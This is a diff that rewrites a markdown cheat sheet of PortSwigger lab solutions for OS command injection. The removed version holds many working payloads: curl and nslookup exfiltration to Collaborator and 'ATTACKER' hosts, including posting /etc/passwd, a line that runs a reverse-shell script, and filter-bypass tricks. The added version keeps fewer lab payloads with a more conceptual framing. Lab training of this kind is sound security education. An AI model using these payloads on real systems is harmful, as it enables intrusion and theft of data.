@@ -1,307 +1,405 @@
-# OS Command Injection — PortSwigger Labs Cheat Sheet REMASTERED
+# OS Command Injection – PortSwigger Solutions & Payload Reference
 
-This document reorganizes PortSwigger Web Security Academy material and community lab notes by **exploitation path**, rather than by scattered payloads. Use it as an ordered checklist when testing command injection.
+## 1. Where to Test
+
+OS command injection happens when an application passes user-controlled input to an operating system command without proper protection.
+
+Look for features that process user input through system commands.
+
+### Common Parameters to Test
+
+| Parameter | Example |
+|---|---|
+| `productId` | `productId=1` |
+| `storeId` | `storeId=1` |
+| `email` | `email=user@example.com` |
+| `filename` | `filename=report.pdf` |
+| `host` | `host=example.com` |
+| `ip` | `ip=127.0.0.1` |
+| `domain` | `domain=example.com` |
+| `file` | `file=document.txt` |
+| `command` | `command=status` |
+| `path` | `path=/images/logo.png` |
+
+### Common Places to Inspect
+
+1. Product availability checks.
+2. Store or location selection.
+3. Email functionality.
+4. DNS lookup features.
+5. Network diagnostic tools.
+6. File processing functionality.
+7. Image resizing or conversion.
+8. Backup and export functionality.
+9. Hostname or IP address lookup.
+10. Features that interact with external system utilities.
+
+**Burp Suite Tip:** Inspect GET parameters, POST parameters, JSON properties, and relevant HTTP headers. Pay attention to values that might be passed to system commands.
 
 ---
 
-## 1. Core Separators and Command Substitution
+## 2. Core Command Separators
 
-Whether injection succeeds depends first on the **shell context** of the input: whether it is inside quotes, whether spaces or special characters are filtered, and whether the application appends extra arguments.
+Command separators allow multiple commands to be included in one shell input.
 
-### General separators (Linux / Windows)
-
-| Separator | Behavior | Notes |
-|---|---|---|
-| `&` | Runs the first command in the background and **executes the second command regardless of whether the first succeeds** | Often the most reliable general separator; it breaks out of appended arguments |
-| `&&` | Executes the second command **only if the first succeeds** | Useful for confirming whether the injection point really executes commands |
-| `\|` | Pipes stdout of the first command into stdin of the second | Commonly used for blind time-delay injection: `\| sleep 10` |
-
-### Unix/Linux only
+### General Separators
 
 | Separator | Behavior |
 |---|---|
-| `;` | Executes commands sequentially regardless of the first command's result |
-| Newline (`%0a` / `0x0a`) | Statement terminator; often missing from blacklists |
-| `` `cmd` `` | Inline command substitution; result is embedded in the original command |
-| `$(cmd)` | Same as backticks, easier to nest |
+| `&` | Runs the following command without waiting for the previous command to succeed. |
+| `&&` | Runs the second command only if the first succeeds. |
+| `\|` | Sends the first command's output to the second command. |
 
-### Escaping quote context
+### Linux / Unix Separators
 
-If the input lands inside quotes in the original command, close the quote first and then inject:
+| Separator | Behavior |
+|---|---|
+| `;` | Executes commands sequentially. |
+| Newline | Separates commands. |
+| `` `command` `` | Executes a command and inserts its output. |
+| `$(command)` | Command substitution. |
 
-```text
-" ; whoami ; #
-' ; whoami ; #
+### Important Differences
+
+```bash
+whoami ; pwd
 ```
+Executes both commands.
 
-Use `#` to comment out the remaining original content.
+```bash
+whoami && pwd
+```
+Executes `pwd` only if `whoami` succeeds.
+
+```bash
+whoami || pwd
+```
+Executes `pwd` only if `whoami` fails.
+
+```bash
+whoami | pwd
+```
+Sends the output of `whoami` to `pwd` through a pipe.
+
+```bash
+echo $(whoami)
+```
+Executes `whoami` and displays its output through `echo`.
+
+**Remember:** `|` and `||` have completely different meanings.
 
 ---
 
-## 2. Blind Injection Paths (in Priority Order)
+## 3. Visible Output Injection
 
-When command output is not returned in the HTTP response, try the following paths in order. The three paths decrease in reliability but complement each other by scenario.
+### Lab 1: OS Command Injection, Simple Case
 
-### Path 1: Time delay (most general)
+**Level:** Apprentice
 
-Use this to **confirm whether injection exists**. It does not depend on output reflection or an external channel.
+**Technique:** Reflected command output.
 
-**Linux**
+**Parameters to test:**
+- `productId`
+- `storeId`
+
+**Example payloads:**
+
+```text
+productId=1&storeId=1;whoami
+```
+
+```text
+productId=1&storeId=1|whoami
+```
+
+**Explanation:**
+- The application uses the supplied values when executing an operating system command.
+- An injected command executes alongside the original command.
+- If the output is reflected in the HTTP response, the executed command's result becomes visible.
+
+**Key takeaway:** Start by identifying whether command output is returned directly in the response.
+
+---
+
+## 4. Blind OS Command Injection
+
+Blind command injection occurs when commands execute successfully but their output is not displayed in the HTTP response.
+
+There are three main techniques covered by these labs:
+
+1. Time delay.
+2. Output redirection.
+3. Out-of-band interaction (OAST).
+
+### Lab 2: Blind OS Command Injection with Time Delays
+
+**Level:** Practitioner
+
+**Technique:** Time-based detection.
+
+**Example Linux payloads:**
 
 ```bash
 ; sleep 10 ;
-| sleep 10
-& sleep 10 &
-$(sleep 10)
-`sleep 10`
 ```
 
-**Windows**
+```bash
+| sleep 10
+```
+
+```bash
+$(sleep 10)
+```
+
+**Example Windows payloads:**
 
 ```cmd
 & ping -n 11 127.0.0.1 &
+```
+
+```cmd
 & timeout /t 10 &
 ```
 
-`ping -n 11` sends 11 packets, which takes roughly 10 seconds. It can be less suspicious than `sleep` because `ping` is a common legitimate tool on servers.
+**Explanation:**
+- The injected command introduces a delay.
+- Observe the HTTP response time.
+- If the response takes noticeably longer, it may indicate successful command execution.
 
-> **Note:** If the application executes commands **asynchronously** (it returns immediately and the command runs in the background), time delays may be unreliable. In that case, go directly to Path 3.
+**Important:**
+- Linux commonly uses `sleep` for delays.
+- Windows commonly uses `ping` or `timeout`.
+- Asynchronous execution can make time-based detection unreliable.
 
-### Path 2: Redirect output to the web root
+### Lab 3: Blind OS Command Injection with Output Redirection
 
-If the server has a **writable web-accessible directory**, this is the fastest way to retrieve full output.
+**Level:** Practitioner
 
-```bash
-& whoami > /var/www/static/whoami.txt &
-& whoami > /var/www/images/output.txt &
-```
+**Technique:** Output redirection.
 
-Then access `https://target-site/whoami.txt` in the browser.
-
-In PortSwigger lab CINJ.03, the writable directory is `/var/www/images/`, and the payload is:
+**Example payload from the lab:**
 
 ```text
 ' & whoami > /var/www/images/whoami.txt "
 ```
 
-> Output redirection requires knowing the **physical path of the web root**. Common paths include `/var/www/html/`, `/var/www/static/`, and `/var/www/images/`. You can infer the path from error messages, `/etc/passwd` disclosure, path traversal probing, or other file disclosure issues.
+**Explanation:**
+- `whoami` retrieves the current system user.
+- `>` redirects command output into a file.
+- `/var/www/images/` is the writable directory used in this lab.
+- The resulting file can be accessed through the application's web server.
 
-### Path 3: Out-of-Band (OAST / Burp Collaborator)
+**Important concepts:**
 
-When there is no output reflection and no writable web-accessible file, use a DNS or HTTP out-of-band channel. **PortSwigger official labs CINJ.04 and CINJ.05 both use this path.**
+| Symbol | Meaning |
+|---|---|
+| `>` | Redirects output into a file, replacing existing content. |
+| `>>` | Appends output to an existing file. |
+| `/var/www/images/` | Web-accessible directory used in this lab. |
 
-**First confirm out-of-band interaction**
+**Key takeaway:** Blind execution does not necessarily mean output cannot be retrieved. Output redirection can make it accessible through a web-accessible location.
 
-```bash
-& nslookup UNIQUE-ID.oastify.com &
-& curl http://UNIQUE-ID.oastify.com/ &
-```
+### Lab 4: Blind OS Command Injection with Out-of-Band Interaction
 
-**Exfiltrate data over DNS**
+**Level:** Practitioner
 
-```bash
-& nslookup `whoami`.UNIQUE-ID.oastify.com &
-```
+**Technique:** OAST.
 
-In Burp Collaborator, you will see a DNS query such as:
+**Tool:** Burp Collaborator.
 
-```text
-wwwuser.UNIQUE-ID.oastify.com
-```
-
-The prefix is the result of `whoami`.
-
-**Exfiltrate data over HTTP / curl**
+**Example payload:**
 
 ```bash
-& curl http://UNIQUE-ID.oastify.com/$(whoami) &
-& curl -d "$(cat /etc/passwd)" http://UNIQUE-ID.oastify.com/ &
+`nslookup UNIQUE-ID.oastify.com`
 ```
 
-`curl -d` sends file contents as the POST body, which is useful for larger data.
+**Explanation:**
+- `nslookup` performs a DNS lookup.
+- The unique Collaborator domain identifies the interaction.
+- Burp Collaborator monitors incoming DNS requests.
+- A received interaction indicates that the application executed the command and made an external DNS request.
+
+**Important:** This technique is useful when:
+- Command output is not reflected.
+- A writable web directory is unavailable.
+- Commands execute asynchronously.
+
+### Lab 5: Blind OS Command Injection with Out-of-Band Data Exfiltration
+
+**Level:** Practitioner
+
+**Technique:** OAST-based data retrieval.
+
+**Example payload:**
+
+```bash
+$(nslookup `whoami`.UNIQUE-ID.oastify.com)
+```
+
+**Explanation:**
+- The command substitution executes another command.
+- Its output becomes part of the DNS lookup.
+- Burp Collaborator records the resulting DNS interaction.
+- The unique subdomain can reveal information about the executed command.
+
+**Key takeaway:** OAST can confirm command execution and, in authorized labs, demonstrate that command output can be transmitted through an external interaction.
 
 ---
 
-## 3. Filter Bypass Quick Reference
+## 5. Filter Bypass Concepts
 
-When `;`, spaces, keywords, or slashes are filtered, try the following directions.
+Applications sometimes block certain characters or words. However, simple filtering does not guarantee that shell input is safe.
 
-### Spaces are filtered
+### A. Space Filtering
 
-```bash
-cat${IFS}/etc/passwd
-cat$IFS$9/etc/passwd
-{cat,/etc/passwd}
-cat</etc/passwd
-cat%09/etc/passwd
-```
+**Concept:** Some shell syntax can represent whitespace without using a literal space.
 
-`${IFS}` is the shell's internal field separator, which contains space and tab by default. `$9` can sometimes replace a space depending on context. `{cat,/etc/passwd}` uses **brace expansion**, where the comma replaces the space.
-
-### Keywords are filtered
+Common examples to recognize:
 
 ```bash
-w'h'o'am'i
-wh""oami
-who$@ami
-a=who;b=ami;$a$b
+${IFS}
+$IFS
 ```
 
-### Slash `/` is filtered
+**Explanation:**
+- `IFS` stands for Internal Field Separator.
+- It normally contains whitespace characters such as spaces and tabs.
+- Shell expansion can change how input is interpreted.
 
-```bash
-${PATH:0:1}etc${PATH:0:1}passwd
-cat${IFS}${PATH:0:1}etc${PATH:0:1}passwd
-```
+### B. Keyword Filtering
 
-`${PATH:0:1}` is `/`.
+**Concept:** Some filters block specific command names instead of preventing shell execution.
 
-### Command substitution / encoding bypass
+**Explanation:**
+- Filtering a few command names is not a reliable security control.
+- Different shell parsing and expansion behavior can produce unexpected results.
 
-```bash
-echo d2hvYW1p | base64 -d | sh
-$(printf '\x77\x68\x6f\x61\x6d\x69')
-```
+### C. Slash Filtering
 
-The second payload decodes to `whoami`.
+**Concept:** Some filters attempt to block `/` to prevent access to absolute paths.
 
-### Comment truncation
+**Explanation:**
+- Shell variables and expansion mechanisms can affect how paths are interpreted.
+- Blocking one character does not replace proper input validation.
 
-If the injection point has shell-appended arguments after it, truncate them with `#`:
+### D. Newline and Tab Handling
 
-```bash
-0xdf;bash${IFS}/tmp/rev.sh#
-```
+| Encoding | Meaning |
+|---|---|
+| `%0a` | Newline |
+| `%09` | Tab |
+| `%20` | Space |
+| `%26` | `&` |
+| `%3b` | `;` |
+| `%7c` | `\|` |
 
-Everything after `#`, including the original appended `-p 22 hostname` and similar arguments, is ignored.
-
-### Newline / tab fallback
-
-Blacklists often target `;`, `&`, `|`, and spaces, but miss `%0a` and `%09`:
-
-```text
-productID=1%0awhoami
-productID=1%0acurl%09http://ATTACKER/
-```
+**Explanation:**
+- These are URL-encoded representations of characters.
+- Applications may decode them before processing input.
+- Always understand how many decoding stages occur.
 
 ---
 
-## 4. PortSwigger Lab Payload Mapping
+## 6. PortSwigger Lab Mapping
 
-| Lab | Level | Path | Key payload |
-|---|---|---|---|
-| **CINJ.01** — OS command injection, simple case | Apprentice | Reflected output | `productId=1&storeId=1\|whoami` or `;whoami` |
-| **CINJ.02** — Blind OS command injection with time delays | Practitioner | Time delay | `"; ping -c 10 127.0.0.1; echo "a` or `email=x\|\|ping+-c+10+127.0.0.1\|\|` |
-| **CINJ.03** — Blind OS command injection with output redirection | Practitioner | Output redirection | `' & whoami > /var/www/images/whoami.txt "` |
-| **CINJ.04** — Blind OS command injection with out-of-band interaction | Practitioner | OAST interaction | `` `nslookup UNIQUE-ID.oastify.com` `` |
-| **CINJ.05** — Blind OS command injection with out-of-band data exfiltration | Practitioner | OAST exfiltration | `` $(nslookup `whoami`.UNIQUE-ID.oastify.com) `` |
-
-> In CINJ.02, some notes use a Unicode dash in `ping –c 4 127.0.0.1`. When sending the actual request, use the ASCII hyphen: `ping -c 4 127.0.0.1`.
-
-Additional Practitioner payload notes from the original notes:
-
-```text
-email=x||ping+-c+10+127.0.0.1||
-email=x||whoami>var/www/images/output.txt||
-ping -c 4 127.0.0.1; whoami
-```
-
-Command behavior examples:
-
-```text
-whoami ; pwd       -> executes two commands
-whoami | pwd       -> executes both commands; the second receives piped stdin
-whoami || pwd      -> executes pwd only if whoami fails
-whoami && pwd      -> executes pwd only if whoami succeeds
-sleep 5 &          -> background execution in many shells
-echo $(whoami)     -> command substitution
-echo `whoami`      -> command substitution
-xxxx | sleep 5     -> blind OS command injection test
-```
-
-To escape letter filtering or confirm execution, use variants such as:
-
-```text
-;sleep 10;
-& sleep 10 #
-; sleep 10 ||
-|| sleep 10 ||
-; whoami > /var/www/images/output.txt
-```
-
-Check **every parameter**, not only the obvious ones.
+| Lab | Level | Technique |
+|---|---|---|
+| CINJ.01 – OS command injection, simple case | Apprentice | Reflected output |
+| CINJ.02 – Blind OS command injection with time delays | Practitioner | Time-based detection |
+| CINJ.03 – Blind OS command injection with output redirection | Practitioner | Output redirection |
+| CINJ.04 – Blind OS command injection with out-of-band interaction | Practitioner | OAST interaction |
+| CINJ.05 – Blind OS command injection with out-of-band data exfiltration | Practitioner | OAST data retrieval |
 
 ---
 
-## 5. Detection Checklist (Execute in Order)
+## 7. Initial Information Gathering
 
-During real testing, run the following sequence on **each parameter**. Do not skip steps.
-
-1. **Reflection probe**  
-   ```text
-   ; echo UNIQUE ;
-   & echo UNIQUE &
-   | echo UNIQUE
-   ```  
-   If the `UNIQUE` string appears in the response, proceed to information gathering.
-
-2. **Time delay**  
-   ```text
-   ; sleep 10 ;
-   ```  
-   Measure response time. If the delay is not obvious, try:
-   ```text
-   | sleep 10
-   & sleep 10 &
-   $(sleep 10)
-   ```  
-   On Windows:
-   ```cmd
-   & ping -n 11 127.0.0.1 &
-   ```
-
-3. **Output redirection**  
-   If the web root path is known or can be inferred:
-   ```bash
-   & whoami > /var/www/static/o.txt &
-   ```  
-   Then fetch `/o.txt`.
-
-4. **OAST interaction**  
-   ```bash
-   & nslookup UNIQUE.oastify.com &
-   ```  
-   Wait for a DNS query in Burp Collaborator.
-
-5. **OAST exfiltration**  
-   ```bash
-   & nslookup `whoami`.UNIQUE.oastify.com &
-   ```  
-   Observe the subdomain prefix in Collaborator.
-
-**Initial information-gathering commands once execution is confirmed**
+Once command execution has been confirmed in an authorized lab, these commands help identify the environment.
 
 | Purpose | Linux | Windows |
 |---|---|---|
-| Current user | `whoami` / `id` | `whoami` |
-| Operating system | `uname -a` / `cat /etc/os-release` | `ver` |
-| Network configuration | `ifconfig` / `ip a` | `ipconfig /all` |
-| Processes | `ps -ef` | `tasklist` |
-
-These are the initial reconnaissance commands recommended by PortSwigger.
+| Current user | `whoami` | `whoami` |
+| User information | `id` | `whoami /all` |
+| Operating system | `uname -a` | `ver` |
+| Network configuration | `ip a` | `ipconfig` |
+| Running processes | `ps -ef` | `tasklist` |
+| Current directory | `pwd` | `cd` |
 
 ---
 
-## 6. Common Pitfalls
+## 8. Detection Checklist
 
-- **`||` is not an "OR pipe".**  
-  `whoami || pwd` means "if `whoami` fails, execute `pwd`". It does not pipe the output of `whoami` into `pwd`. A pipe is the single vertical bar `|`.
+Use this checklist when testing each potentially vulnerable input in an authorized environment.
 
-- **`; whoami | pwd` executes two commands.**  
-  `;` separates `whoami` and `pwd`. The `|` before `pwd` is just a pipe symbol; `whoami` output is piped to `pwd`, but `pwd` ignores stdin and still executes as the second command.
+- [ ] Identify parameters that may reach operating system commands.
+- [ ] Inspect GET and POST parameters.
+- [ ] Inspect JSON request properties.
+- [ ] Check whether command output appears in the response.
+- [ ] Determine whether the application uses Linux or Windows.
+- [ ] Understand the shell context and existing command structure.
+- [ ] Check whether execution is synchronous or asynchronous.
+- [ ] Identify whether output is reflected or hidden.
+- [ ] Understand whether the application performs URL decoding.
+- [ ] Record the vulnerable parameter and evidence.
 
-- **Asynchronous execution defeats time delays.**  
-  If commands run asynchronously in the background, the `sleep` delay will not be reflected in the HTTP response time. PortSwigger explicitly states that CINJ.04 executes asynchronously, so time delay is not usable there; OAST is required.
+### Choosing the Detection Method
 
-- **Do not think in terms of "sanitizing" filters.**  
-  PortSwigger explicitly notes that escaping shell metacharacters is fundamentally unreliable, and blacklist bypass space is large. In real testing, try different separators and encodings first rather than assuming a character is "safely filtered".
+| Observation | Relevant technique |
+|---|---|
+| Output appears in HTTP response | Reflected output |
+| Output is hidden, response is delayed | Time-based detection |
+| Server has a writable web directory | Output redirection |
+| Execution is blind and asynchronous | OAST interaction |
+| External interaction contains command output | OAST data retrieval |
+
+---
+
+## 9. Common Mistakes
+
+**1. Confusing `|` with `||`**
+
+- `|` is a pipe.
+- `||` is a conditional OR operator.
+
+**2. Assuming every command produces visible output**
+
+Blind command injection may execute successfully without returning command output.
+
+**3. Relying only on time delays**
+
+Asynchronous execution can prevent delays from appearing in the HTTP response.
+
+**4. Confusing URL encoding with command execution**
+
+URL encoding changes how characters are represented. It does not automatically execute commands.
+
+**5. Assuming Linux and Windows behave identically**
+
+Different operating systems and shells support different commands and syntax.
+
+**6. Assuming a blocked character means the application is secure**
+
+Filtering individual characters is not a reliable way to prevent command injection.
+
+---
+
+## 10. Final Key Takeaways
+
+| Concept | Remember |
+|---|---|
+| Command separators | Allow multiple commands to be processed. |
+| Reflected output | Command results appear in the HTTP response. |
+| Blind injection | Commands execute without visible output. |
+| Time delay | Helps detect hidden command execution. |
+| Output redirection | Sends output into a file. |
+| OAST | Detects external DNS or HTTP interactions. |
+| Data exfiltration | Demonstrates that command output can leave the application. |
+| Filter bypass | Simple character blacklists are unreliable. |
+
+**Main Lesson:** OS command injection occurs when an application passes untrusted user input into an operating system command without safely separating data from executable instructions.
+
+**Recommended Tools:**
+- Burp Suite Repeater
+- Burp Suite Intruder
+- Burp Collaborator
+- Browser Developer Tools
